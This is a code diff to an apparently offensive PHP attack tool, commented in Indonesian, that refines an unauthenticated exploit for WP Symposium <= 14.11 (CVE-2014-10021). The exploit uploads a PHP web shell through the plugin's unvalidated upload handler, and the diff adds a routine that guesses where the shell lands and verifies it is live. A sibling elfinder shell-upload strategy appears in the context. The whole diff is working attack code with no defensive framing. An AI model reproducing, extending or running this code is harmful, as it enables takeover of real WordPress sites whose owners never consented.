@@ -57,6 +57,35 @@ function try_elfinder(Http $h, $uploadsUrl, $shellName) {
 
 // ------------------------------------------------------------------ strategi unauth tambahan
 
+/**
+ * Kandidat URL shell wp-symposium: upload_dir `./<rand>/` relatif ikut cwd PHP — gak selalu folder script.
+ * Urutan: folder script (server/php), root WP (base), root host + ancestor base (WP di subdir, cwd = public_html),
+ * wp-admin, wp-content, plugins, folder plugin, server, uploads.
+ */
+function wps_candidates(Http $h, $dirUrl, $rand, $shellName) {
+    $rel = $rand . '/' . $shellName;
+    $c = [
+        $dirUrl . $rel,
+        $h->u('/' . $rel),
+    ];
+    $origin = preg_replace('#^(https?://[^/]+).*$#i', '$1', $h->base);
+    $basePath = trim((string) parse_url($h->base, PHP_URL_PATH), '/');
+    if ($origin !== '' && $basePath !== '') {
+        $seg = explode('/', $basePath);
+        while ($seg) {
+            array_pop($seg);
+            $c[] = $origin . ($seg ? '/' . implode('/', $seg) : '') . '/' . $rel;
+        }
+    }
+    $c[] = $h->u('/wp-admin/' . $rel);
+    $c[] = $h->u('/wp-content/' . $rel);
+    $c[] = $h->u('/wp-content/plugins/' . $rel);
+    $c[] = $h->u('/wp-content/plugins/wp-symposium/' . $rel);
+    $c[] = $h->u('/wp-content/plugins/wp-symposium/server/' . $rel);
+    $c[] = $h->u('/wp-content/uploads/' . $rel);
+    return array_values(array_unique($c));
+}
+
 /** upload shell via WP Symposium <= 14.11 (CVE-2014-10021): UploadHandler tanpa validasi ekstensi */
 function try_wpsymposium(Http $h, $shellName) {
     $rand = 'bbhx' . bin2hex(random_bytes(5));
@@ -74,15 +103,19 @@ function try_wpsymposium(Http $h, $shellName) {
             'files[]'      => new CURLFile(local_shell_file(), 'application/x-php', $shellName),
         ]);
         if ($r['code'] !== 200) { dbg("wp-symposium $ep: code " . $r['code']); continue; }
-        // upload_dir relatif ./<rand>/ -> ikut cwd PHP: folder script (umum) atau docroot
-        $cands = [
-            $dirUrl . $rand . '/' . $shellName,
-            $h->u('/' . $rand . '/' . $shellName),
-        ];
+        // Response JSON handler: files[0] = {name, size, type, error?, url?}. `url` cuma tebakan handler
+        // (upload_url yang kita kirim + nama file) — bukan bukti file beneran ada / bisa dieksekusi.
+        $j = json_decode((string) $r['body'], true);
+        $f0 = (is_array($j) && isset($j['files'][0]) && is_array($j['files'][0])) ? $j['files'][0] : null;
+        $upErr = ($f0 && !empty($f0['error'])) ? (string) $f0['error'] : '';
+        $cands = [];
+        if ($f0 && !empty($f0['url']) && preg_match('#^https?://#i', (string) $f0['url'])) $cands[] = (string) $f0['url'];
+        foreach (wps_candidates($h, $dirUrl, $rand, $shellName) as $u) $cands[] = $u;
+        $cands = array_values(array_unique($cands));
         foreach ($cands as $u) {
             if (verify_shell($h, $u)) return $u;
         }
-        dbg('wp-symposium ' . $ep . ': upload tidak terverifikasi (body ' . substr(strip_tags($r['body']), 0, 160) . ')');
+        dbg('wp-symposium ' . $ep . ': upload tidak terverifikasi (handler ' . ($upErr !== '' ? 'error: ' . $upErr : 'ok') . '; ' . count($cands) . ' kandidat; body ' . substr(strip_tags((string) $r['body']), 0, 160) . ')');
     }
     return null;
 }
